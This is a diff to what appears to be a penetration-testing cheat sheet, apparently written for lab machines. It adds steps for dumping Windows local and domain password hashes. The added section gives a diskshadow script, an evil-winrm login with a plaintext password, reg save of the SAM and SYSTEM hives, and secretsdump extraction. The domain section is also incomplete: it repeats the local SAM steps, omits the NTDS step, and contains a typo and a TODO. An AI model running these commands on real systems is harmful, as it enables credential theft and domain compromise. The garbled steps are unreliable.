@@ -57,10 +57,9 @@ Import-Module .\PowerUp.ps1; Invoke-AllChecks
 .\SharpHound.exe -c All
 ```
 
-##### Dump hash database
+##### Dump local hash database
 Prerequisite : 
-- SeBackupPrivilege
-- SeRestorePrivilege
+- TODO
 
 ```
 # Within Evil-WinRM
@@ -73,3 +72,36 @@ download system
 samdump2 system sam
 impacket-secretsdump -sam sam -system system LOCAL
 ```
+
+##### Dump domain hash database
+Prerequisite : 
+- SeBackupPrivilege
+- SeRestorePrivilege
+
+###### Using shadowcopy
+Write the following script.cmd and upload it to target. A space may be required at the end of each line because of parsing issues that may occur.
+```
+set verbose on 
+set metadata C:\Windows\Temp\test.cab 
+set context persistent 
+add volume C: alias cdrive 
+create 
+expose %cdrive% E: 
+```
+
+Upload to target and run
+```
+evil-winrm -i 10.129.234.71 -u caroline.robinson -p 'ClemClem123!'
+upload script.cmd
+diskshadow /s script.cmd
+```
+
+# Within Evil-WinRM
+reg save hklm\system .\system
+reg save hklm\sam.\sam
+download sam
+download system
+
+# Outside Evil-WinRM, use one of the commands below
+samdump2 system sam
+impacket-secretsdump -sam sam -system system LOCAL
